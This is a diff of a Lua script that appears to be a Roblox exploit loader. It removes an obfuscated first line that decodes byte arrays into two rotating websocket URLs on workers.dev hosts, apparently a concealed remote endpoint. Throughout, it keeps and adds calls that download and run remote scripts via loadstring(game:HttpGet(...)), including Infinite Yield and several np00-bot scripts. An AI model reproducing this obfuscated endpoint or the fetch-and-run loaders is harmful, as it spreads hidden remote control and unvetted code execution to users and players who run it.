@@ -1,12 +1,6 @@
-local D=function(t)local s="" for i=1,#t do s=s..string.char(t[i]) end return s end;local A={119,115,115,58,47,47,115,101,114,118,101,114,49,46,118,112,97,99,99,49,49,50,50,46,119,111,114,107,101,114,115,46,100,101,118,47,119,115};local B={119,115,115,58,47,47,115,101,114,118,101,114,50,45,100,111,116,46,103,117,121,115,51,48,51,52,49,46,119,111,114,107,101,114,115,46,100,101,118,47,119,115};_G.s=D(math.floor(os.time()/43200)%2==0 and A or B)
 pcall(function()
     loadstring(game:HttpGet('https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source'))()
 end)
-
-pcall(function()
-    loadstring(game:HttpGet('https://raw.githubusercontent.com/np00-bot/rawr/refs/heads/main/Chat%20cloud%20new'))()
-end)
-
 
 pcall(function()
 loadstring(game:HttpGet('https://raw.githubusercontent.com/np00-bot/rawr/refs/heads/main/Np%20tp'))()
@@ -345,4 +339,8 @@ YesBtn.MouseButton1Click:Connect(function() ScreenGui:Destroy() end)
 
 pcall(function()
 loadstring(game:HttpGet('https://raw.githubusercontent.com/np00-bot/rawr/refs/heads/main/Bindable%20connection'))()
+end)
+
+pcall(function()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/np00-bot/rawr/refs/heads/main/Chat%20cloud%20new'))()
 end)
